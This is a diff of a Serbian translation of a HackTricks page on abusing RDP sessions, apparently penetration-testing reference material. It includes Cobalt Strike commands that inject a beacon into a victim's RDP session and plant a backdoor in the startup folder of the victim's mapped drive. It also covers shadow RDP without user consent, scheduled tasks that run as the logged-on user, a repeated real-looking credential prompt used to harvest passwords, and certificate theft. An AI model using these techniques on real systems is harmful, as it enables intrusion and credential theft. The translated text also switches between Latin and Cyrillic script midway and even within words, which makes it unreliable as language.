@@ -1,8 +1,8 @@
-# Zloupotreba RDP sesija
+# <span class="translation-source-anchor" id="rdp-sessions-abuse"></span>Zloupotreba RDP sesija
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## RDP Process Injection
+## <span class="translation-source-anchor" id="rdp-process-injection"></span>Ubacivanje koda u RDP proces
 
 Ako **spoljna grupa** ima **RDP pristup** **računaru** u trenutnom domenu, napadač koji kompromituje taj računar može da sačeka da se član grupe poveže.
 
@@ -32,19 +32,19 @@ beacon> inject 4960 x64 tcp-local
 ## From that beacon you can just run powerview modules interacting with the external domain as that user
 ```
 
-Proverite **druge načine za krađu sesija pomoću drugih alata** [**na ovoj stranici.**](../../network-services-pentesting/pentesting-rdp.md#session-stealing)
+Pogledajte [**ovu stranicu**](../../network-services-pentesting/pentesting-rdp.md#session-stealing) za **druge načine krađe sesija pomoću drugih alata** .
 
-## Relay autentifikacije između sesija
+## <span class="translation-source-anchor" id="cross-session-authentication-relay"></span>Prenos autentifikacije između sesija
 
-**Aktivna konzolna ili RDP sesija** drugog korisnika domena takođe može biti korisna kada imate shell sa nižim privilegijama na istom hostu. DCOM aktivacija između sesija može navesti odgovarajući COM server u toj interaktivnoj sesiji da se autentifikuje, a alati kao što su RemotePotato0 ili KrbRelay mogu da uhvate ili proslede tu autentifikaciju. Prijavljeni korisnik ne mora biti administrator domena: usko definisano pravo u direktorijumu, poput dozvole za čitanje lozinke kojom se upravlja preko gMSA, može biti dovoljno za dalji pivot.<sup>[[6]](#references)[[7]](#references)[[9]](#references)</sup>
+**Aktivna konzolna ili RDP sesija** drugog korisnika domena takođe je koristan trag ako imate ljusku sa nižim privilegijama na istom hostu. Aktiviranje DCOM-a između sesija može da navede odgovarajući COM server u toj interaktivnoj sesiji da se autentifikuje, a alati kao što su RemotePotato0 ili KrbRelay mogu da uhvate ili prenesu tu autentifikaciju. Prijavljeni korisnik ne mora biti administrator domena: za dalji prelazak mogu biti dovoljne i usko ograničene dozvole nad direktorijumom, kao što je dozvola za čitanje upravljane lozinke gMSA naloga.<sup>[[6]](#references)[[7]](#references)[[9]](#references)</sup>
 
-Počnite od ID-ja sesije i identiteta iz komande `query user`, `qwinsta` ili postojećeg popisa sesija u winPEAS-u. Tretirajte ih kao **kandidate**, a ne kao dokaz da postoji putanja za relay. Važni su COM klasa, nivoi impersonacije i autentifikacije, dostupnost sesije, usmeravanje kroz firewall/OXID, zaštite ciljnog protokola i efektivna prava prijavljenog korisnika. KrbRelay dokumentuje primere za LDAP, HTTP, SMB i NTLM između sesija, ali te putanje zavise od verzije i konfiguracije. LDAP channel binding je još jedna prepreka za relay na ciljnom sistemu. Konkretno, projekat RemotePotato0 navodi da je njegov prvobitni scenario RPC-to-LDAP eksploatacije ispravljen 2022. godine; nemojte zaključivati da je LDAP relay uspešan samo na osnovu vidljive sesije.<sup>[[6]](#references)[[7]](#references)[[8]](#references)[[10]](#references)</sup>
+Počnite od ID-a sesije i identiteta dobijenih pomoću `query user`, `qwinsta` ili iz postojeće evidencije sesija alata winPEAS. Smatrajte ih **mogućim kandidatima**, a ne dokazom da postoji putanja za prenos autentifikacije. Važni su COM klasa, njeni nivoi impersonacije i autentifikacije, dostupnost sesije, rutiranje kroz zaštitni zid/OXID, zaštita ciljnog protokola i efektivne dozvole prijavljenog naloga. KrbRelay opisuje primere prenosa autentifikacije između sesija za LDAP, HTTP, SMB i NTLM, ali te putanje zavise od verzije i konfiguracije. LDAP channel binding predstavlja još jednu prepreku za prenos autentifikacije na ciljnom sistemu. Konkretno, projekat RemotePotato0 navodi da je prvobitni scenario iskorišćavanja RPC-a za LDAP otklonjen 2022. godine; nemojte zaključivati da je prenos autentifikacije putem LDAP-a uspešan samo na osnovu vidljive sesije.<sup>[[6]](#references)[[7]](#references)[[8]](#references)[[10]](#references)</sup>
 
 ## RDPInception
 
-Ako korisnik pristupi **mašini preko RDP-a** dok ga **napadač** tamo **čeka**, napadač će moći da **ubaci beacon u korisnikovu RDP sesiju**, a ako je **žrtva montirala svoj disk** prilikom pristupa preko RDP-a, **napadač bi mogao da mu pristupi**.
+Ako korisnik pristupi **računaru putem RDP-a** dok ga tamo **čeka** **napadač** , napadač će moći da **ubaci beacon u korisnikovu RDP sesiju** , a ako je **žrtva povezala svoj disk** prilikom pristupa putem RDP-a, **napadač bi mogao da mu pristupi**.
 
-U tom slučaju možete jednostavno **kompromitovati** **originalni računar žrtve** tako što ćete u **fasciklu za pokretanje** upisati **backdoor**.
+U tom slučaju možete jednostavno da **kompromitujete** **žrtvin** **prvobitni računar** tako što ćete upisati **backdoor** u **fasciklu za pokretanje pri podizanju sistema**.
 
 ```bash
 # Wait til someone logs in:
@@ -78,11 +78,11 @@ beacon> cd \\tsclient\c\Users\<username>\AppData\Roaming\Microsoft\Windows\Start
 beacon> upload C:\Payloads\pivot.exe
 ```
 
-## Shadow RDP
+## <span class="translation-source-anchor" id="shadow-rdp"></span>RDP senčenje
 
-Ako ste **local admin** na hostu na kom žrtva već ima **aktivnu RDP sesiju**, možda ćete moći da **pregledate/upravljate tom radnom površinom bez krađe lozinke ili dumpovanja LSASS-a**.<sup>[[1]](#references)</sup>
+Ako ste **lokalni administrator** na hostu na kom žrtva već ima **aktivnu RDP sesiju**, možda ćete moći da **pregledate ili kontrolišete njenu radnu površinu bez krađe lozinke ili izbacivanja sadržaja LSASS-a**.<sup>[[1]](#references)</sup>
 
-Ovo zavisi od **Remote Desktop Services shadowing** smernica sačuvanih u:<sup>[[2]](#references)</sup><sup>[[3]](#references)</sup>
+To zavisi od **politike senčenja usluge udaljene radne površine** , koja je sačuvana u:<sup>[[2]](#references)</sup><sup>[[3]](#references)</sup>
 
 ```text
 HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services\Shadow
@@ -90,11 +90,11 @@ HKLM\Software\Policies\Microsoft\Windows NT\Terminal Services\Shadow
 
 Zanimljive vrednosti:
 
-- `0`: Onemogućeno
+- `0`: Disabled
 - `1`: `EnableInputNotify` (kontrola, potrebno je odobrenje korisnika)
 - `2`: `EnableInputNoNotify` (kontrola, **nije potrebno odobrenje korisnika**)
-- `3`: `EnableNoInputNotify` (samo za pregled, potrebno je odobrenje korisnika)
-- `4`: `EnableNoInputNoNotify` (samo za pregled, **nije potrebno odobrenje korisnika**)
+- `3`: `EnableNoInputNotify` (само преглед, потребно је одобрење корисника)
+- `4`: `EnableNoInputNoNotify` (само преглед, **без одобрења корисника**)
 
 ```cmd
 :: Check the policy
@@ -108,13 +108,13 @@ quser /server:<HOST>
 mstsc /v:<HOST> /shadow:<SESSION_ID> /control /noconsentprompt /prompt
 ```
 
-Ovo je posebno korisno kada je privilegovani korisnik povezan preko RDP-a ostavio otključanu radnu površinu, KeePass sesiju, MMC konzolu, sesiju pregledača ili administratorsku ljusku otvorenu.
+Ово је посебно корисно када привилеговани корисник повезан преко RDP-а остави откључану радну површину, KeePass сесију, MMC конзолу, сесију прегледача или администраторску љуску отвореном.
 
-## Scheduled Tasks As Logged-On User
+## <span class="translation-source-anchor" id="scheduled-tasks-as-logged-on-user"></span>Планирани задаци у име пријављеног корисника
 
-Ako ste **lokalni admin**, a ciljni korisnik je **trenutno prijavljen**, Task Scheduler može da pokrene kod **kao taj korisnik, bez njegove lozinke**.<sup>[[1]](#references)</sup><sup>[[4]](#references)</sup>
+Ако сте **локални администратор** и циљни корисник је **тренутно пријављен**, Планер задатака може да покрене код **у име тог корисника без његове лозинке**.<sup>[[1]](#references)</sup><sup>[[4]](#references)</sup>
 
-Time se postojeća sesija žrtve pretvara u primitivu za izvršavanje:
+Тако се постојећа сесија пријаве жртве претвара у механизам за извршавање:
 
 ```cmd
 schtasks /create /S <HOST> /RU "<DOMAIN\\user>" /SC ONCE /ST 00:00 /TN "Updater" /TR "cmd.exe /c whoami > C:\\Windows\\Temp\\whoami.txt"
@@ -123,56 +123,56 @@ schtasks /run /S <HOST> /TN "Updater"
 
 Notes:
 
-- Ako korisnik **nije prijavljen**, Windows obično zahteva lozinku za kreiranje zadatka koji se izvršava kao taj korisnik.
-- Ako je korisnik **prijavljen**, zadatak može ponovo da koristi postojeći kontekst prijave.
-- Ovo je praktičan način da se izvrše GUI radnje ili pokrenu binarne datoteke unutar sesije žrtve bez pristupa LSASS-u.
+- Ако корисник **није пријављен**, Windows обично захтева лозинку да би направио задатак који се извршава у његово име.
+- Ако је корисник **пријављен**, задатак може поново да користи постојећи контекст пријаве.
+- Ово је практичан начин за извршавање радњи у графичком окружењу или покретање бинарних датотека у сесији жртве, без приступа процесу LSASS.
 
-## Zloupotreba CredUI prompta iz sesije žrtve
+## <span class="translation-source-anchor" id="credui-prompt-abuse-from-the-victim-session"></span>Злоупотреба CredUI упита из сесије жртве
 
-Kada možete da izvršavate kod **unutar interaktivne radne površine žrtve** (na primer, putem **Shadow RDP-a** ili **zakazanog zadatka koji se izvršava kao taj korisnik**), možete da prikažete **pravi Windows prompt za akreditive** pomoću CredUI API-ja i prikupite akreditive koje žrtva unese.<sup>[[1]](#references)</sup>
+Када будете могли да извршавате код **унутар интерактивне радне површине жртве** (на пример, путем **Shadow RDP-а** или **планираног задатка који се извршава у име тог корисника**), можете да прикажете **прави Windows упит за акредитиве** помоћу CredUI API-ја и прикупите акредитиве које жртва унесе.<sup>[[1]](#references)</sup>
 
-Relevantni API-ji:
+Релевантни API-ји:
 
 - `CredUIPromptForWindowsCredentials`
 - `CredUnPackAuthenticationBuffer`
 
-Uobičajeni tok:
+Uobičajen tok:
 
-1. Pokrenite binarnu datoteku u sesiji žrtve.
-2. Prikažite prompt za domenску autentifikaciju koji odgovara brendiranju trenutnog domena.
-3. Raspakujte vraćeni bafer za autentifikaciju.
-4. Proverite unete akreditive i po želji nastavite da prikazujete prompt dok se ne unesu važeći akreditivi.
+1. Покрените бинарну датотеку у сесији жртве.
+2. Прикажите упит за доменску аутентификацију који користи визуелни идентитет тренутног домена.
+3. Распакујте враћени бафер за аутентификацију.
+4. Проверите унете акредитиве и, по жељи, наставите са приказивањем упита док се не унесу важећи акредитиви.
 
-Ovo je korisno za **phishing na hostu** jer prompt prikazuju standardni Windows API-ji, a ne lažni HTML obrazac.
+Ово је корисно за **пецање на рачунару жртве** , јер упит приказују стандардни Windows API-ји, а не лажни HTML образац.
 
-## Zahtevanje PFX-a u kontekstu žrtve
+## <span class="translation-source-anchor" id="requesting-a-pfx-in-the-victim-context"></span>Захтевање PFX сертификата у контексту жртве
 
-Isti primitiv **zakazanog zadatka koji se izvršava kao korisnik** može da se koristi za zahtevanje **sertifikata/PFX-a kao prijavljene žrtve**. Taj sertifikat kasnije može da se koristi za **AD autentifikaciju** kao taj korisnik, čímе se u potpunosti izbegава крађа лозинке.<sup>[[1]](#references)</sup><sup>[[5]](#references)</sup>
+Исти механизам **планираног задатка у име корисника** може да се употреби за захтевање **сертификата/PFX-а у име пријављене жртве**. Тај сертификат се касније може користити за **AD аутентификацију** у име тог корисника, чиме се крађа лозинке у потпуности избегава.<sup>[[1]](#references)</sup><sup>[[5]](#references)</sup>
 
-Tok na visokom nivou:
+Ток на високом нивоу:
 
-1. Steknite **lokalne admin** privilegije na hostu na kom je žrtva prijavljena.
-2. Pokrenite logiku za upis/izvoz kao žrtva pomoću **zakazanog zadatka**.
+1. Стекните **администраторска права на локалном рачунару** на рачунару на који је жртва пријављена.
+2. Покрените логику за упис/извоз у име жртве помоћу **планираног задатка**.
 3. Izvezite dobijeni **PFX**.
-4. Upotrebite PFX za PKINIT / AD autentifikaciju zasnovanu na sertifikatu.
+4. Koristite PFX za PKINIT / AD autentifikaciju zasnovanu na sertifikatima.
 
-Pogledajte AD CS stranice za naknadnu zloupotrebu:
+Pogledajte stranice o AD CS-u za dodatne mogućnosti zloupotrebe:
 
 {{#ref}}
 ad-certificates/account-persistence.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [SensePost - Od ravnih mreža do zaključanih domena pomoću modela tiering-a](https://sensepost.com/blog/2026/from-flat-networks-to-locked-up-domains-with-tiering-models/)
-- [2] [Microsoft Learn – opcije `mstsc` shadow-session-a](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc)
-- [3] [NetExec - PR za Shadow RDP plugin #465](https://github.com/Pennyw0rth/NetExec/pull/465)
+- [1] [SensePost - Od ravnih mreža do zaključanih domena uz modele slojevitosti](https://sensepost.com/blog/2026/from-flat-networks-to-locked-up-domains-with-tiering-models/)
+- [2] [Microsoft Learn – opcije za senčenje sesije u `mstsc`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/mstsc)
+- [3] [NetExec - PR #465 za dodatak Shadow RDP](https://github.com/Pennyw0rth/NetExec/pull/465)
 - [4] [NetExec - modul schtask_as](https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/schtask_as.py)
-- [5] [NetExec - PR za zahtevanje PFX-a putem zakazanog zadatka #908](https://github.com/Pennyw0rth/NetExec/pull/908)
+- [5] [NetExec - PR #908 za zahtev PFX-a putem zakazanog zadatka](https://github.com/Pennyw0rth/NetExec/pull/908)
 - [6] [RemotePotato0 - DCOM aktivacija između sesija i trenutna ograničenja](https://github.com/antonioCoco/RemotePotato0)
-- [7] [KrbRelay - primeri relay-a između sesija i zahtevi za CLSID](https://github.com/cube0x0/KrbRelay)
+- [7] [KrbRelay - primeri prenosa između sesija i zahtevi za CLSID](https://github.com/cube0x0/KrbRelay)
 - [8] [Microsoft - komanda query session](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/query-session)
 - [9] [Microsoft - atribut ms-DS-GroupMSAMembership](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
-- [10] [Microsoft - vezivanje LDAP kanala i zaštita od relay napada](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding)
+- [10] [Microsoft - LDAP vezivanje kanala i zaštita od prenosa](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/ldap-channel-binding)
 
 {{#include ../../banners/hacktricks-training.md}}
